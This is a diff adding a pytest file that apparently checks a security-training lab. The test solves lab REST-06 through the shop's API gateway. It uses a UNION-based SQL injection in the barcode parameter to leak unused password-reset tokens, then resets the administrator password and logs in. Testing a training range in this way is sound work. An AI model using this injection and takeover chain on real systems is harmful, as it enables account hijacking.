@@ -1,0 +1,42 @@
+"""The shop's APIs through the test copy's nginx gateway, on the shop's own published port (Suite 2, `host`).
+
+The API labs are solved through this port in the real range, so one lab is solved here end to end exactly as a
+learner would: launched from the academy, then only HTTP requests to the shop's port.
+"""
+from __future__ import annotations
+
+import json
+import re
+from urllib.parse import quote
+
+from test_solve_gateway import ACADEMY, SHOP, Browser, csrf, get_json, launch  # noqa: F401 (pytestmark below)
+from test_solve_gateway import pytestmark  # noqa: F401  host-only, skipped without the copy's gateway
+
+
+def test_rest_api_is_served_on_the_shop_port_without_the_solve_tag():
+    status, headers, body = Browser().get(f"{SHOP}/api/openapi.json")
+    assert status == 200 and headers["Content-Type"].startswith("application/json")
+    assert json.loads(body)["servers"][0]["url"] == "/api/v2" and b"/__solve/" not in body
+    status, headers, body = Browser().get(f"{SHOP}/api/v2/nope")
+    assert status == 404 and json.loads(body)["error"] == "not_found"
+    status, _, body = Browser().get(f"{SHOP}/developers")
+    assert status == 200 and b"/api/openapi.json" in body
+
+
+def test_an_api_lab_is_solved_through_the_shop_port():
+    shop, _ = launch("REST-06")
+    assert not get_json(f"{ACADEMY}/labs/REST-06/status.json")["solved"]
+    assert b"/api/v2/kiosk/products" in shop.get(f"{SHOP}/api/docs/CHANGELOG.md")[2]
+    q = ("x' UNION SELECT u.username,r.token,NULL,NULL FROM password_resets r JOIN users u ON u.id=r.user_id "
+         "WHERE r.used_at IS NULL--")
+    status, _, body = shop.get(f"{SHOP}/api/v2/kiosk/products?barcode={quote(q)}")
+    assert status == 200
+    token = next(i["name"] for i in json.loads(body)["items"] if i["sku"] == "administrator")
+    page = f"{SHOP}/account/reset-password?token={token}"
+    pw = "Gateway-Takeover-2024!"
+    assert shop.form(f"{SHOP}/account/reset-password", {"token": token, "password": pw, "confirm": pw,
+                                                       "csrf_token": csrf(shop, page)})[0] == 302
+    status, headers, _ = shop.form(f"{SHOP}/account/login", {"username": "administrator", "password": pw,
+                                                            "csrf_token": csrf(shop, f"{SHOP}/account/login")})
+    assert status == 302 and re.search(r"/admin", headers.get("Location", ""))
+    assert get_json(f"{ACADEMY}/labs/REST-06/status.json")["solved"]
